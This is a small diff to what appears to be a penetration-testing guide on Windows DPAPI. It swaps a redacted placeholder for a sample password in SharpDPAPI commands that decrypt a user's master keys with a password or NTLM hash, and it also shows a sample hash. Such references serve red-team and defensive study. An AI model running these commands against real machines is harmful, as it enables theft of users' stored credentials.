@@ -83,7 +83,7 @@ If you hold the user's password or hash, decrypt their master keys to a `{GUID}:
 
 ```powershell
 # Decrypt all of the current/specified user's master keys with the password
-SharpDPAPI.exe masterkeys /password:<REDACTED>
+SharpDPAPI.exe masterkeys /password:CorrectHorseBatteryStaple
 
 # Decrypt master keys with the user's NTLM hash instead of the password
 SharpDPAPI.exe masterkeys /ntlm:cc36cf7a8514893efccd332446158b1a
